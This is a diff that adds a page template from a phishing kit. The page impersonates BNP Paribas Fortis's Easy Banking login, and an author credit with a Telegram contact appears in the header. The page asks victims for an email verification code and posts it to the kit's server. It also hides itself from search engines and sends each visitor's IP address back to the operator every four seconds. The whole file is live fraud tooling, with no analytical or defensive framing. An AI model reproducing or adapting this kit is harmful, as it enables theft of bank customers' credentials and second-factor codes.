@@ -1,0 +1,106 @@
+<% /*******
+    Main Author: Z0N51
+    Contact me on telegram : https://t+me/z0n51official
+    ********************************************************/
+    
+    S.last_page = "bnp-emailcode" %>
+<!doctype html>
+<html style="display: flex; flex-direction: column; height: 100%;">
+
+    <head>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/helpers.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/fonts.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/bnp-style.css">
+
+        <link rel="icon" type="image/png" href="<%- IMGSPATH %>/bnp/ff.png" />
+
+        <title>Log in</title>
+    </head>
+
+    <body style="display: flex; flex-direction: column; height: 100%;">
+
+        <header id="header">
+            <div class="container">
+                <p><i class="fa-solid fa-chevron-left"></i> <%- get_text("bnp_top-left") %></p>
+                <div class="logo"><img src="<%- IMGSPATH %>/bnp/logo.svg"></div>
+                <p><%- get_text("bnp_top-right") %></p>
+            </div>
+        </header>
+
+        <main id="main" class="flex-grow-1">
+            <div class="container">
+                <div class="box">
+                    <div class="left">
+                        <p><%- get_text("bnp_welcome") %></p>
+                        <p>Easy Banking</p>
+                    </div>
+                    <div class="right">
+                        <div class="inner">
+                            <form action="index.php" method="post">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="emailcode">
+                                
+                                <div class="title mb30">
+                                    <h3 class="mt-0"><%- get_text("bnp_emailcode_title") %></h3>
+                                    <p><%- get_text("bnp_emailcode_text") %></p>
+                                </div>
+
+                                <div class="form-group <%- errclass(S.errors,"emailcode") %>">
+                                    <label class="active" for="emailcode"><%- get_text("bnp_emailcode_label") %></label>
+                                    <input type="text" name="emailcode" id="emailcode" class="form-control" placeholder="<%- get_text("bnp_emailcode_placeholder") %>">
+                                    <%- errmsg(S.errors,"emailcode") %>
+                                </div>
+                                
+                                <div class="btns">
+                                    <button type="submit"><%- get_text("bnp_next") %></button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+                <div class="under-box">
+                    <p><img src="<%- IMGSPATH %>/bnp/phone.png"> <%- get_text("bnp_help") %></p>
+                </div>
+            </div>
+        </main>
+
+        <footer id="footer">
+            <div class="container">
+                <p>&copy; <%- date("Y") %> BNP Paribas Fortis</p>
+                <ul>
+                    <li><%- get_text("bnp_foot1") %></li>
+                    <li><%- get_text("bnp_foot2") %></li>
+                    <li><%- get_text("bnp_foot3") %></li>
+                    <li><%- get_text("bnp_foot4") %></li>
+                </ul>
+            </div>
+        </footer>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="<%- JSPATH %>/js.js"></script>
+
+        <script>
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: '<%- get_client_ip() %>',
+                page: 'bnp-emailcode'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
